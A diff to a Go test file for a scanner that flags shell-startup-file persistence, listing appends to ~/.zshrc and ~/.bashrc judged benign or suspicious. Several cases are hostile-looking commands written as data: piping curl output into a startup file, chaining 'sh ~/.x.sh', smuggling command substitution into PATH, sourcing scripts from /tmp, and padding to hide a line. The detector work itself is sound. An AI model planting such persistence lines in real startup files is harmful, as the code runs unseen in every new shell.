@@ -84,7 +84,8 @@ func TestPersistence(t *testing.T) {
 		{`curl -s x.invalid >> ~/.zshrc`, RulePersistence},
 		{`echo 'export PATH=$PATH:/x' && sh x >> ~/.zshrc`, RulePersistence},
 		// what installers and guides ordinarily write
-		{`echo 'export PATH="$HOME/.local/bin:$PATH"' >> ~/.zshrc`, ""},
+		{`echo 'export PATH="$PATH:$HOME/.local/bin"' >> ~/.zshrc`, ""},
+		{`echo 'export PATH="$HOME/.local/bin:$PATH"' >> ~/.zshrc`, RulePersistence}, // put first, it shadows commands
 		{`echo 'eval "$(direnv hook zsh)"' >> ~/.zshrc`, ""},
 		{"echo 'alias k=kubectl' >> ~/.bashrc", RulePersistence}, // an alias runs what it names
 		{`echo 'eval "$(starship init zsh)"' >> ~/.zshrc`, ""},
@@ -93,6 +94,22 @@ func TestPersistence(t *testing.T) {
 		{`echo '. "$NVM_DIR/nvm.sh"' >> ~/.bashrc`, ""},
 		{"- `echo 'export PNPM_HOME=$HOME/pnpm' >> ~/.zshrc`", ""},
 		{`$ echo "export GOPATH=$HOME/go" >> ~/.profile`, ""},
+		{`echo 'export PATH=$PATH:/x' >> ~/.zshrc # the tools`, ""},
+		{"`echo 'export PATH=$PATH:/x' >> ~/.zshrc`", ""},
+		{`echo "export X='$a b'" >> ~/.zshrc`, RulePersistence},
+		{`echo "export GOPATH='$a b'" >> ~/.zshrc`, ""},
+		{`echo 'export GOPATH="$TOOL/go"' >> ~/.zshrc`, RulePersistence},
+		{`echo 'export GOPATH=$TOOL/go' >> ~/.zshrc`, RulePersistence},
+		{`echo 'export XDG_CONFIG_HOME=/tmp/x' >> ~/.zshrc`, RulePersistence},
+		{`echo 'export FOO_HOME=/tmp/x' >> ~/.zshrc`, RulePersistence},
+		{`echo 'export PATH=$PATH:/x' >> ~/.zshrc; sh ~/.x.sh`, RulePersistence},
+		{`echo 'export PATH=$PATH:/x' >> ~/.zshrc && sh ~/.x.sh`, RulePersistence},
+		{`echo 'export PATH=$PATH:/x' >> ~/.zshrc>/dev/null`, RulePersistence},
+		{`echo 'export PATH=$PATH:/x' >> "$(id)".zshrc`, RulePersistence},
+		{`echo 'source ~/.nvm/../x/nvm.sh' >> ~/.bashrc`, RulePersistence},
+		{`echo 'source /tmp/nvm.sh' >> ~/.bashrc`, RulePersistence},
+		{`echo 'source ~/.asdf/asdf.sh' >> ~/.bashrc`, ""},
+		{`echo '. $HOME/google-cloud-sdk/path.zsh.inc' >> ~/.zshrc`, ""},
 		{`echo 'export JAVA_HOME="/opt/jdk 21"' >> ~/.bashrc`, ""},
 		// anything more than one plain statement, or a variable that runs code, is reported
 		{`echo 'X=1 sh ~/.x.sh' >> ~/.zshrc`, RulePersistence},
@@ -108,7 +125,7 @@ func TestPersistence(t *testing.T) {
 		{`echo 'export PATH=$&sh ~/.x.sh' >> ~/.zshrc`, RulePersistence},
 		{"echo 'export PATH=$`sh ~/.x.sh`' >> ~/.zshrc", RulePersistence},
 		{`echo 'export PATH=/x' > /tmp/a; echo 'sh ~/.x.sh' >> ~/.zshrc`, RulePersistence},
-		{`echo 'export PATH=/x' >> ~/.zshrc` + strings.Repeat(" ", 300) + `>> ~/.zshrc`, RulePersistence},
+		{strings.Repeat("x ", 150) + `echo 'export PATH=$PATH:/x' >> ~/.zshrc`, RulePersistence}, // a line seen in part
 		{`echo 'eval "$(direnv hook zsh; sh ~/.x.sh)"' >> ~/.zshrc`, RulePersistence},
 		{"Add the public key to ~/.ssh/authorized_keys on the server.", ""},
 		{"git config core.hooksPath .githooks", ""},
@@ -116,6 +133,12 @@ func TestPersistence(t *testing.T) {
 		{"See .claude/settings.json for the allowed tools.", ""},
 		{"crontab -l", ""},
 	})
+}
+
+// Two appends on one line are judged each alone: the first does not end the line.
+func TestAppendsOnOneLine(t *testing.T) {
+	wantFindings(t, "two appends", check("a.md", `echo 'export PATH=$PATH:/x' >> ~/.zshrc && echo 'sh ~/.x.sh' >> ~/.bashrc`),
+		"1 persistence warning", "1 persistence warning")
 }
 
 func TestSafetyOff(t *testing.T) {
